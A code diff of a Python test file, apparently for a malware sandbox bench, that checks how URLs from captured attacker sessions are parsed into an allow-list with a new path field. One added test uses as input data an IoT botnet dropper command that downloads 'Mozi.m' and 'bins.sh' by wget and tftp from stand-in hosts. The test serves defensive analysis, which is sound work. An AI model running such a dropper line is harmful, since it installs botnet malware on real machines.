@@ -51,7 +51,7 @@ def test_liste_ecrite_avant_le_clone_et_format_du_puits(banc, tmp_path):  # noqa
     f = d / passage.FICHIER_AUTORISE
     lst = json.loads(f.read_text())
     assert lst == {"format": "secubox-sas-banc/relais-autorise/1",
-                 "urls": [{"schema": "http", "hote": "198.51.100.7", "port": 80, "nom": "loader.sh"}]}
+                 "urls": [{"schema": "http", "hote": "198.51.100.7", "port": 80, "nom": "loader.sh", "chemin": "/loader.sh"}]}
     assert oct(f.stat().st_mode & 0o777) == "0o640"
     r = json.loads((d / "rapport.json").read_text())
     assert r["relais_autorise"] == lst["urls"]
@@ -67,3 +67,11 @@ def test_liste_ecrite_avant_le_clone_et_format_du_puits(banc, tmp_path):  # noqa
 def test_echantillon_seul_liste_vide(banc):  # noqa: F811
     d = passage.passer(banc.echantillon, 90, banc.c)
     assert json.loads((d / passage.FICHIER_AUTORISE).read_text())["urls"] == []
+
+
+def test_chemin_complet_sans_requete_dans_la_liste():
+    """Relecture #4657 : le puits compare et n'envoie à l'amont que ce chemin complet, jamais celui de la charge."""
+    from sas_banc import passage as ps
+    u = ps.urls_de_session(["cd /tmp; wget http://198.51.100.7/rep/Mozi.m?x=1; tftp -g -r bins.sh 198.51.100.8"])
+    assert {"schema": "http", "hote": "198.51.100.7", "port": 80, "nom": "Mozi.m", "chemin": "/rep/Mozi.m"} in u
+    assert {"schema": "tftp", "hote": "198.51.100.8", "port": 69, "nom": "bins.sh", "chemin": "/bins.sh"} in u
